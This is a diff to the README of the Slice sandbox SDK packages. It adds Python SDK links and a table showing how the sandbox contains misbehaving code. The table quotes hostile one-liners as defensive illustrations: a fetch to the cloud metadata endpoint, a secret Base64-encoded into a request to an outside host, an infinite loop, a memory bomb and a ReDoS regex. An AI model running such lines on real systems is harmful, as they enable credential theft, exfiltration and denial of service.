@@ -14,12 +14,15 @@ On your machine for free, or on Slice Cloud with a free account.
 [![Node.js](https://img.shields.io/badge/node-%3E%3D18-339933)](https://nodejs.org)
 [![TypeScript](https://img.shields.io/badge/types-included-3178c6)](packages/sdk/src/types.ts)
 [![License: MIT](https://img.shields.io/badge/license-MIT-green)](LICENSE)
+[![Python SDK](https://img.shields.io/pypi/v/slicevm?label=python%20sdk&color=3775a9)](https://github.com/slicevm/sdk-python)
+[![Slice Cloud](https://img.shields.io/badge/Slice%20Cloud-free%20plan-1a5ae0)](https://slicevm.com/pricing/)
 
 [Website](https://slicevm.com) |
 [Docs](https://slicevm.com/docs/cloud/) |
 [Playground](https://slicevm.com/playground/) |
 [Pricing](https://slicevm.com/pricing/) |
-[Runtime](https://github.com/slicevm/slice)
+[Runtime](https://github.com/slicevm/slice) |
+[Python](https://github.com/slicevm/sdk-python)
 
 </div>
 
@@ -29,8 +32,8 @@ Your agent writes code. Your customers upload formulas, plugins and transforms. 
 to run that code, and it should not be your server, your network or your secrets.
 
 [Slice](https://github.com/slicevm/slice) is a Rust microVM runtime for JavaScript and
-TypeScript. Each run gets a fresh isolate that boots in **0.86 µs** (median), has no network unless you
-grant it, cannot read your environment, and stops at a hard memory, CPU and time limit.
+TypeScript. Each run gets a fresh isolate that boots in **0.87 µs** (median, Linux, runtime 0.17), has no network
+unless you grant it, cannot read your environment, and stops at a hard memory, CPU and time limit.
 This repository holds the npm packages that put it in your hands:
 
 | Package | Use it for |
@@ -41,6 +44,9 @@ This repository holds the npm packages that put it in your hands:
 | [`@slicevm/ai-sdk`](packages/ai-sdk) | A code execution tool for the [AI SDK](https://ai-sdk.dev): models run code in a sandbox. |
 | [`@slicevm/langchain`](packages/langchain) | The same tool for [LangChain.js](https://docs.langchain.com/oss/javascript/langchain/overview) and LangGraph agents. |
 | [`@slicevm/mastra`](packages/mastra) | The same tool for [Mastra](https://mastra.ai) agents. |
+
+Using Python? The same SDK, MCP server and agent tools (LangChain, OpenAI Agents SDK) are on PyPI:
+`pip install "slicevm[local]"`, from [slicevm/sdk-python](https://github.com/slicevm/sdk-python).
 
 ## Why Slice
 
@@ -61,6 +67,21 @@ This repository holds the npm packages that put it in your hands:
   resource. A missing npm package fails with `ERR_MODULE_NOT_FOUND` instead of a silent `undefined`.
 - **Replayable.** Seed `Math.random` and `Date.now` to reproduce a run exactly, and roll state
   back with `Slice.checkpoint()` and `Slice.restore()`.
+
+## Untrusted code, contained
+
+Every run starts with no filesystem, network, environment or subprocess access. What happens
+when the code misbehaves, the same locally and on Slice Cloud:
+
+| The code does | You get |
+| :--- | :--- |
+| `while (true) {}` | `ok: false`, `violation: "CpuFuelExhausted: ..."`: the fuel budget stops it deterministically, in microseconds |
+| `"x".repeat(1e9)` | `MemoryCeilingExceeded`: the heap cage refuses it; your process is untouched |
+| `await fetch("http://169.254.169.254/latest/meta-data/")` | A catchable `ERR_SLICE_NET_DENIED`: no network unless you allow a host, and metadata and private addresses stay blocked even then |
+| `fetch("https://api.partner.com/?k=" + btoa(secret))` | `EgressDlpViolation`: even to a host you allowed, a secret named in `auditEgress` is caught raw or Base64 encoded before anything leaves |
+| `/^(a+)+$/.test("a".repeat(32) + "b")` | `CpuFuelExhausted` or `WallClockExceeded`, whichever limit comes first, instead of a stuck worker |
+
+Every refused attempt, including ones the code caught, is listed in `deniedCapabilities`.
 
 ## Start in one line: give your AI agent a sandbox
 
@@ -267,6 +288,7 @@ All are published from GitHub Actions with npm provenance.
 - [MCP server](https://slicevm.com/docs/cloud/mcp/) and [Functions](https://slicevm.com/docs/cloud/functions/)
 - [Slice Cloud from the CLI](https://slicevm.com/docs/cloud/cli/): sign up, deploy, keys and CI
 - [Runtime handbook](https://slicevm.com/docs/general/) and [benchmarks](https://slicevm.com/docs/general/benchmarks-testing-and-docker-suite/)
+- [Python SDK](https://slicevm.com/docs/cloud/python/) ([slicevm/sdk-python](https://github.com/slicevm/sdk-python))
 
 Questions and bug reports: [open an issue](https://github.com/slicevm/sdk/issues). Problems in
 the runtime itself belong in [slicevm/slice](https://github.com/slicevm/slice/issues).
